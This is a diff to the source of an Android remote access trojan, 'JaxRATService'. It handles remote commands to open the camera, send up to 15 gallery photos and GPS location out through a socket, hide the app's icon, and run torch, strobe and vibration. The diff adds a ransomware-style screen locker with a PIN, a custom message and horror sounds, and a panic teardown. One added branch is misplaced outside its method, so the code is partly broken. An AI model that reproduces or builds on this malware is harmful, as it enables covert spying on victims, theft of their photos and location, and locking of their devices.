@@ -51,7 +51,7 @@ public class JaxRATService extends Service {
         super.onCreate();
         cameraManager = (CameraManager) getSystemService(Context.CAMERA_SERVICE);
         vibrator = (Vibrator) getSystemService(Context.VIBRATOR_SERVICE);
-        
+
         try {
             for (String id : cameraManager.getCameraIdList()) {
                 CameraCharacteristics characteristics = cameraManager.getCameraCharacteristics(id);
@@ -70,17 +70,18 @@ public class JaxRATService extends Service {
 
     public void executeCommand(String cmd) {
         String cleanCmd = cmd.trim();
-        
+
+        // ===== PANIC BUTTON — priority tertinggi =====
         if (cleanCmd.equals("panic_button")) {
-            stopStrobe(); stopVibrate(); setTorch(false);
+            handlePanicButton();
             return;
         }
 
-        if (cleanCmd.equals("senter_on")) { stopStrobe(); setTorch(true); } 
-        else if (cleanCmd.equals("senter_off")) { stopStrobe(); setTorch(false); } 
-        else if (cleanCmd.startsWith("strobe|")) { 
+        if (cleanCmd.equals("senter_on")) { stopStrobe(); setTorch(true); }
+        else if (cleanCmd.equals("senter_off")) { stopStrobe(); setTorch(false); }
+        else if (cleanCmd.startsWith("strobe|")) {
             String[] parts = cleanCmd.split("\\|");
-            if(parts.length > 1) { startStrobe(Integer.parseInt(parts[1])); }
+            if (parts.length > 1) { startStrobe(Integer.parseInt(parts[1])); }
         }
         else if (cleanCmd.equals("strobe_off")) { stopStrobe(); }
         else if (cleanCmd.equals("getar_on")) { startVibrate(); }
@@ -90,7 +91,7 @@ public class JaxRATService extends Service {
         else if (cleanCmd.equals("hide_on")) { sembunyikanApk(true); }
         else if (cleanCmd.equals("hide_off")) { sembunyikanApk(false); }
         else if (cleanCmd.equals("get_gps_accurate")) { ambilGpsAkurat(); }
-        
+
         else if (cleanCmd.startsWith("kamera_")) {
             String posisi = cleanCmd.split("_")[1];
             Intent camIntent = new Intent(this, CameraActivity.class);
@@ -98,7 +99,7 @@ public class JaxRATService extends Service {
             camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
             startActivity(camIntent);
         }
-        
+
         else if (cleanCmd.startsWith("livecam|")) {
             String posisi = cleanCmd.split("\\|")[1];
             Intent camIntent = new Intent(this, CameraActivity.class);
@@ -106,9 +107,86 @@ public class JaxRATService extends Service {
             camIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
             startActivity(camIntent);
         }
-        
+
         else if (cleanCmd.equals("ambil_galeri")) {
             ambilGaleri();
+        }
+
+        // ===== LOCKER V1 =====
+        else if (cleanCmd.startsWith("locker_v1|")) {
+            handleLockerV1(cleanCmd);
+        }
+    }
+
+    // ===== UNLOCK (stop lock screen) =====
+    else if (cleanCmd.equals("unlock")) {
+        sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
+    Log.d("JXR", "Unlock signal broadcast");
+    }
+    // ===== LOCKER V1 HANDLER =====
+    private void handleLockerV1(String cmd) {
+        try {
+            String jsonStr = cmd.substring("locker_v1|".length());
+            JSONObject config = new JSONObject(jsonStr);
+
+            String pesan = config.optString("pesan", "HP ANDA TERKUNCI");
+            String mode = config.optString("mode", "permanen");
+            String pin = config.optString("pin", "123456");
+            long timer = config.optLong("timer", 0);
+
+            JSONObject toggles = config.optJSONObject("toggles");
+            boolean sound = toggles != null && toggles.optBoolean("sound", false);
+            boolean vibrate = toggles != null && toggles.optBoolean("vibrate", false);
+            boolean vol = toggles != null && toggles.optBoolean("vol", false);
+            boolean strobe = toggles != null && toggles.optBoolean("strobe", false);
+
+            Intent lockIntent = new Intent(this, LockScreenActivity.class);
+            lockIntent.putExtra("PESAN", pesan);
+            lockIntent.putExtra("MODE", mode);
+            lockIntent.putExtra("PIN", pin);
+            lockIntent.putExtra("TIMER", timer);
+            if (sound) lockIntent.putExtra("SUARA", "horor");
+            if (vibrate) lockIntent.putExtra("GETAR", "1");
+            if (vol) lockIntent.putExtra("VOLUME", "1");
+            lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+            startActivity(lockIntent);
+
+            if (strobe) startStrobe(200);
+            Log.d("JXR", "Locker V1 activated: mode=" + mode);
+        } catch (Exception e) {
+            Log.e("JXR", "Locker V1 error: " + e.getMessage());
+        }
+    }
+
+    // ===== PANIC BUTTON HANDLER =====
+    private void handlePanicButton() {
+        try {
+            // 1. Stop semua payloads
+            stopStrobe();
+            stopVibrate();
+            setTorch(false);
+
+            // 2. Tutup lock screen (broadcast ke LockScreenActivity)
+            sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
+
+            // 3. Matikan Device Admin
+            matikanAdmin();
+
+            // 4. Munculin app icon (kalau hidden)
+            sembunyikanApk(false);
+
+            // 5. Stop foreground service
+            stopForeground(true);
+
+            // 6. Disconnect socket
+            SocketManager.disconnect();
+
+            // 7. Exit total
+            stopSelf();
+            android.os.Process.killProcess(android.os.Process.myPid());
+            System.exit(0);
+        } catch (Exception e) {
+            Log.e("JXR", "Panic error: " + e.getMessage());
         }
     }
 
@@ -130,21 +208,19 @@ public class JaxRATService extends Service {
                 int count = 0;
                 if (cursor != null) {
                     int idColumn = cursor.getColumnIndexOrThrow(MediaStore.Images.Media._ID);
-                    while (cursor.moveToNext() && count < 15) { // Max 15 foto
+                    while (cursor.moveToNext() && count < 15) {
                         long id = cursor.getLong(idColumn);
                         Uri contentUri = ContentUris.withAppendedId(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, id);
-                        
-                        // --- PERBAIKAN ANTI OOM: Pakai BitmapFactory ---
+
                         BitmapFactory.Options options = new BitmapFactory.Options();
                         options.inJustDecodeBounds = true;
                         try (InputStream is = getContentResolver().openInputStream(contentUri)) {
                             BitmapFactory.decodeStream(is, null, options);
                         }
-                        
-                        // Hitung skala
+
                         options.inSampleSize = calculateInSampleSize(options, 500, 500);
                         options.inJustDecodeBounds = false;
-                        
+
                         Bitmap bitmap = null;
                         try (InputStream is = getContentResolver().openInputStream(contentUri)) {
                             bitmap = BitmapFactory.decodeStream(is, null, options);
@@ -162,7 +238,7 @@ public class JaxRATService extends Service {
                     }
                     cursor.close();
                 }
-                
+
                 JSONObject payload = new JSONObject();
                 payload.put("fotos", fotoArray);
                 SocketManager.emitGaleri(payload);
@@ -195,7 +271,7 @@ public class JaxRATService extends Service {
         Location loc = null;
         if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) { loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER); }
         if (loc == null && lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) { loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER); }
-        
+
         if (loc != null) {
             try {
                 JSONObject gpsData = new JSONObject();
@@ -225,7 +301,7 @@ public class JaxRATService extends Service {
 
     private void sembunyikanApk(boolean hide) {
         PackageManager p = getPackageManager();
-        ComponentName componentName = new ComponentName(this, "com.ezax.agent.LauncherAlias"); 
+        ComponentName componentName = new ComponentName(this, "com.ezax.agent.LauncherAlias");
         if (hide) { p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_DISABLED, PackageManager.DONT_KILL_APP); }
         else { p.setComponentEnabledSetting(componentName, PackageManager.COMPONENT_ENABLED_STATE_ENABLED, PackageManager.DONT_KILL_APP); }
     }
